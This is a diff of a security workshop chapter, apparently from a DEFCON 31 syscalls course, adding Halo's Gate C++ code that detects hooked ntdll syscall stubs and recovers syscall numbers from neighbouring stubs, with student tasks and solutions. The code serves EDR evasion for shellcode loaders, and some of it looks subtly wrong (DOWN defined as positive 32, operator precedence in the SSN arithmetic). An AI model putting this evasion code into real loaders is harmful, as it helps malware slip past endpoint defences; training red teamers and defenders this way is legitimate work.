@@ -508,7 +508,7 @@ int main() {
 To finally retrieve the correct `SSN` for each native function from the memory of `ntdll.dll`, the calculated (absolute) memory address based on the previous steps is used to search for it in the memory of `ntdll.dll`. Then a simple pattern matching is done to check if we are reading the correct or corresponding `syscall stub` from the corresponding native function, and if so, to finally extract the `System Service Number` (SSN) and store it in the `SSN` variable. 
 
 #### Task
-The student's task in this code section is to use x64dbg to look at a (clean, unhooked) syscall stub from a native function, e.g. NtAllocateVirtualMemory, and identify and complete the missing bytes for the opcode comparison in the `GetsyscallNum` and `GetsyscallInstr` functions. Important note, to get the correct opcodes for comparison, you need to check the `1,2,3,6 and 7 byte` starting from `0x4c`, which is the start of each syscall stub of a native function. The `4 and 5` are not needed because these bytes represent the high and low byte for the `SSN` that should be extracted if the opcode comparisons were successful.
+The student's task in this code section is to use x64dbg to look at a (clean, unhooked) syscall stub from a native function, e.g. NtAllocateVirtualMemory, and identify and complete the missing bytes for the opcode comparison in the `GetsyscallNum` and `GetsyscallInstr` functions. Important note, to get the correct opcodes for comparison, you need to check the `1,2,3,6 and 7 byte` starting from `0x4c`, which is the start of each syscall stub of a native function. The `4 and 5` are not needed because these bytes represent the high and low byte for the `SSN` that should be extracted if the opcode comparisons were successful. **Note that compared to the code in Bonus Chapter 2, you must also complete the byte values for the `UP` and `DOWN` neighbours.
 
 If it was not possible for you to complete this code section, don`t worry it will work next time and additionally you can find the complete code in the following solution section.
 <details>
@@ -521,33 +521,6 @@ WORD GetsyscallNum(LPVOID addr) {
 
     WORD SSN = NULL;
 
-    while (TRUE) {
-        // Check if the current bytes represent a syscall; if so, we've gone too far.
-        if (*((PBYTE)addr) == 0x0f && *((PBYTE)addr + 1) == 0x05)
-            return FALSE;
-        // Check if the current byte is a return opcode; if so, we've gone too far.
-        if (*((PBYTE)addr) == 0xc3)
-            return FALSE;
-        // Check if the current bytes match the pattern from an unhooked clean syscall stub from a native function e.g. NtAllocateVirtualMemory; if so, return the syscall number.
-        if (*((PBYTE)addr) == 0x4c
-            && *((PBYTE)addr + 1) == 0x8b
-            && *((PBYTE)addr + 2) == 0xd1
-            && *((PBYTE)addr + 3) == 0xb8
-            && *((PBYTE)addr + 6) == 0x00
-            && *((PBYTE)addr + 7) == 0x00) {
-
-            BYTE high = *((PBYTE)addr + 5);
-            BYTE low = *((PBYTE)addr + 4);
-            SSN = (high << 8) | low;
-
-            return SSN;
-        }
-    }
-}
-
-// Function to retrieve address of syscall instruction given an address.
-INT_PTR GetsyscallInstr(LPVOID addr) {
-    // Check if the current bytes match the pattern from an unhooked clean syscall stub from a native function e.g. NtAllocateVirtualMemory; if so, return the syscall number.
     if (*((PBYTE)addr) == 0x4c
         && *((PBYTE)addr + 1) == 0x8b
         && *((PBYTE)addr + 2) == 0xd1
@@ -555,8 +528,93 @@ INT_PTR GetsyscallInstr(LPVOID addr) {
         && *((PBYTE)addr + 6) == 0x00
         && *((PBYTE)addr + 7) == 0x00) {
 
-        return (INT_PTR)addr + 0x12;    // Address of syscall instruction
+        BYTE high = *((PBYTE)addr + 5);
+        BYTE low = *((PBYTE)addr + 4);
+        SSN = (high << 8) | low;
+
+        return SSN;
+
     }
+
+    if (*((PBYTE)addr) == 0xe9 || *((PBYTE)addr + 3) == 0xe9 || *((PBYTE)addr + 8) == 0xe9 ||
+        *((PBYTE)addr + 10) == 0xe9 || *((PBYTE)addr + 12) == 0xe9) {
+
+        for (WORD idx = 1; idx <= 500; idx++) {
+            if (*((PBYTE)addr + idx * DOWN) == 0x4c
+                && *((PBYTE)addr + 1 + idx * DOWN) == 0x8b
+                && *((PBYTE)addr + 2 + idx * DOWN) == 0xd1
+                && *((PBYTE)addr + 3 + idx * DOWN) == 0xb8
+                && *((PBYTE)addr + 6 + idx * DOWN) == 0x00
+                && *((PBYTE)addr + 7 + idx * DOWN) == 0x00) {
+                BYTE high = *((PBYTE)addr + 5 + idx * DOWN);
+                BYTE low = *((PBYTE)addr + 4 + idx * DOWN);
+                SSN = (high << 8) | low - idx;
+
+                return SSN;
+            }
+            if (*((PBYTE)addr + idx * UP) == 0x4c
+                && *((PBYTE)addr + 1 + idx * UP) == 0x8b
+                && *((PBYTE)addr + 2 + idx * UP) == 0xd1
+                && *((PBYTE)addr + 3 + idx * UP) == 0xb8
+                && *((PBYTE)addr + 6 + idx * UP) == 0x00
+                && *((PBYTE)addr + 7 + idx * UP) == 0x00) {
+                BYTE high = *((PBYTE)addr + 5 + idx * UP);
+                BYTE low = *((PBYTE)addr + 4 + idx * UP);
+                SSN = (high << 8) | low + idx;
+
+                return SSN;
+
+            }
+
+        }
+
+    }
+}
+
+// Function to retrieve address of syscall instruction given an address.
+INT_PTR GetsyscallInstr(LPVOID addr) {
+    // Check if the current bytes match the pattern from an unhooked clean syscall stub from a native function e.g. NtAllocateVirtualMemory; if so, return the syscall number.
+    WORD SSN = NULL;
+
+    if (*((PBYTE)addr) == 0x4c
+        && *((PBYTE)addr + 1) == 0x8b
+        && *((PBYTE)addr + 2) == 0xd1
+        && *((PBYTE)addr + 3) == 0xb8
+        && *((PBYTE)addr + 6) == 0x00
+        && *((PBYTE)addr + 7) == 0x00) {
+
+        return (INT_PTR)addr + 0x12;    // syscall
+
+    }
+
+    if (*((PBYTE)addr) == 0xe9 || *((PBYTE)addr + 3) == 0xe9 || *((PBYTE)addr + 8) == 0xe9 ||
+        *((PBYTE)addr + 10) == 0xe9 || *((PBYTE)addr + 12) == 0xe9) {
+
+        for (WORD idx = 1; idx <= 500; idx++) {
+            if (*((PBYTE)addr + idx * DOWN) == 0x4c
+                && *((PBYTE)addr + 1 + idx * DOWN) == 0x8b
+                && *((PBYTE)addr + 2 + idx * DOWN) == 0xd1
+                && *((PBYTE)addr + 3 + idx * DOWN) == 0xb8
+                && *((PBYTE)addr + 6 + idx * DOWN) == 0x00
+                && *((PBYTE)addr + 7 + idx * DOWN) == 0x00) {
+
+                return (INT_PTR)addr + 0x12;
+            }
+            if (*((PBYTE)addr + idx * UP) == 0x4c
+                && *((PBYTE)addr + 1 + idx * UP) == 0x8b
+                && *((PBYTE)addr + 2 + idx * UP) == 0xd1
+                && *((PBYTE)addr + 3 + idx * UP) == 0xb8
+                && *((PBYTE)addr + 6 + idx * UP) == 0x00
+                && *((PBYTE)addr + 7 + idx * UP) == 0x00) {
+
+                return (INT_PTR)addr + 0x12;
+
+            }
+
+        }
+
+    }
+
 }
 
 
@@ -567,7 +625,25 @@ INT_PTR GetsyscallInstr(LPVOID addr) {
    
 </details>
 
+#### Task
+You will also need to use x64dbg to find out how long the x64 syscall stub is from a native function like `NtProtectVirtualMemory` in ntdll.dll.
+<details>
+<summary>Solution</summary>
+    
+```C++
 
+#define UP 32 
+#define DOWN 32
+
+```
+
+<p align="center">
+<img width="500" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f9e83f4a-30c3-4cfd-91d9-2484fa2f26c1"> 
+    </p>
+
+
+![image](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f11644a5-a7ad-4f31-b508-2d23fad20370)
+</details>
 
 ## Limitations
 I think Halos Gate's concept of using direct or indirect syscalls to execute shellcode is still the way to go at this point. 
